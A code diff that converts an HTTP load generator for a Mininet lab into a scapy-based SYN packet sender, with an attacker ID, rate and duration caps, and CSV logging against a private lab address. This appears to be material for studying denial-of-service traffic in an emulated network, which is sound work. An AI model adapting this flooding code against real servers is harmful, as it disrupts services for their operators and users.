@@ -1,10 +1,11 @@
 
 import argparse
 import csv
-import http.client
 import time
 from datetime import datetime
 from pathlib import Path
+from PacketBuilder import build_syn_packet
+from scapy.all import TCP, send, IP
 
 
 SERVER_IP = "10.0.0.1"
@@ -15,43 +16,27 @@ MAX_RATE = 50
 MAX_DURATION = 120
 
 
-def send_request():
-    connection = None
-    start = time.perf_counter()
+def create_packet():
+    packet = build_syn_packet(
+        SERVER_IP,
+        SERVER_PORT,
+        source_port=12345
+    )
 
+    return packet
+
+def send_packet(packet):
     try:
-        connection = http.client.HTTPConnection(
-            SERVER_IP,
-            SERVER_PORT,
-            timeout=5
-        )
+        send(packet, verbose=False)
+        return True
+    except OSError as error:
+        print(f"System error: {error}")
+        return False
 
-        connection.request("GET", "/")
-        response = connection.getresponse()
-        data = response.read()
-
-        latency_ms = (time.perf_counter() - start) * 1000
-
-        if response.status == 200 and len(data) == 10240:
-            status = "SUCCESS"
-        else:
-            status = "FAILED"
-
-    except TimeoutError:
-        latency_ms = (time.perf_counter() - start) * 1000
-        status = "TIMEOUT"
-
-    except OSError:
-        latency_ms = (time.perf_counter() - start) * 1000
-        status = "CONNECTION_ERROR"
-
-    finally:
-        if connection is not None:
-            connection.close()
-
-    return latency_ms, status
-
-
+    except ValueError as error:
+        print(f"Invalid value: {error}")
+        return False
+    
 def start_attack(attacker_id, duration, rate, log_dir):
 
     log_dir = Path(log_dir)
@@ -62,9 +47,9 @@ def start_attack(attacker_id, duration, rate, log_dir):
     interval = 1.0 / rate
     start_time = time.perf_counter()
     end_time = start_time + duration
-    next_request = start_time
+    next_Packet = start_time
 
-    request_id = 0
+    Packet_id = 0
 
     with open(log_file, "w", newline="") as file:
         writer = csv.writer(file)
@@ -72,8 +57,10 @@ def start_attack(attacker_id, duration, rate, log_dir):
         writer.writerow([
             "timestamp",
             "attacker_id",
-            "request_id",
-            "latency_ms",
+            "packet_id",
+            "source_port",
+            "destination_port",
+            "flags",
             "status"
         ])
 
@@ -81,34 +68,50 @@ def start_attack(attacker_id, duration, rate, log_dir):
 
             now = time.perf_counter()
 
-            if now < next_request:
-                time.sleep(min(next_request - now, end_time - now))
+            if now < next_Packet:
+                time.sleep(min(next_Packet - now, end_time - now))
                 continue
 
-            request_id += 1
+            Packet_id += 1
 
-            latency_ms, status = send_request()
+            packet = create_packet()
 
-            writer.writerow([
-                datetime.now().isoformat(),
-                attacker_id,
-                request_id,
-                round(latency_ms, 3),
-                status
-            ])
+            packet_sent = send_packet(packet)
 
-            next_request += interval
+            if packet_sent == True:
+                writer.writerow([
+                    datetime.now().isoformat(),
+                    attacker_id,
+                    Packet_id,
+                    packet[TCP].sport,
+                    packet[TCP].dport,
+                    str(packet[TCP].flags),
+                    "SENT"
+                ])
+            else:
+                writer.writerow([
+                    datetime.now().isoformat(),
+                    attacker_id,
+                    Packet_id,
+                    packet[TCP].sport,
+                    packet[TCP].dport,
+                    str(packet[TCP].flags),
+                    "FAILED"
+                ])
+
+
+            next_Packet += interval
 
             # Undgå at indhente forsinkede requests i en burst
-            next_request = max(next_request, time.perf_counter())
+            next_Packet = max(next_Packet, time.perf_counter())
 
-    print(f"{attacker_id} finished: {request_id} requests")
+    print(f"{attacker_id} finished: {Packet_id} packets created")
 
 
 if __name__ == "__main__":
 
     parser = argparse.ArgumentParser(
-        description="Controlled HTTP load generator for Mininet"
+        description="Controlled SYN packet"
     )
 
     parser.add_argument("--attacker-id", type=str, required=True)
@@ -119,7 +122,7 @@ if __name__ == "__main__":
     args = parser.parse_args()
 
     if not (0 < args.rate <= MAX_RATE):
-        parser.error(f"Rate must be between 0 and {MAX_RATE} req/s")
+        parser.error(f"Rate must be between 0 and {MAX_RATE} packets/s")
 
     if not (0 < args.duration <= MAX_DURATION):
         parser.error(f"Duration must be between 0 and {MAX_DURATION} seconds")
